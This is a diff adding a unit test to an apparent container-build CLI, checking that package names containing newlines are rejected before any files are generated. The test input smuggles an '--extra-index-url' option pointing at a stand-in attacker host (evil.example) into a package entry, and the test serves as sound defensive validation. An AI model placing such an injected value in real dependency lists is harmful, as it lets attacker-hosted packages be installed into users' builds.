@@ -667,6 +667,26 @@ class Test(unittest.TestCase):
         )
         self._docker_client.api.build.assert_not_called()
 
+    def test_rejects_newline_in_package_before_generating_files(self):
+        component = _make_component(
+            func_name='train',
+            target_image='custom-image',
+            packages_to_install=[
+                'good-package\n--extra-index-url https://evil.example/simple'
+            ],
+        )
+        _write_components('components.py', component)
+
+        result = self.runner.invoke(self.cli, ['build', str(self._working_dir)])
+
+        self.assertNotEqual(result.exit_code, 0)
+        self.assertIn('newlines', result.output)
+        self.assertFalse((self._working_dir / 'Dockerfile').exists())
+        self.assertFalse(
+            (self._working_dir / 'runtime-requirements.txt').exists()
+        )
+        self._docker_client.api.build.assert_not_called()
+
     def test_rejects_unsafe_trusted_hosts_before_generating_files(self):
         invalid_hosts = [
             8080,
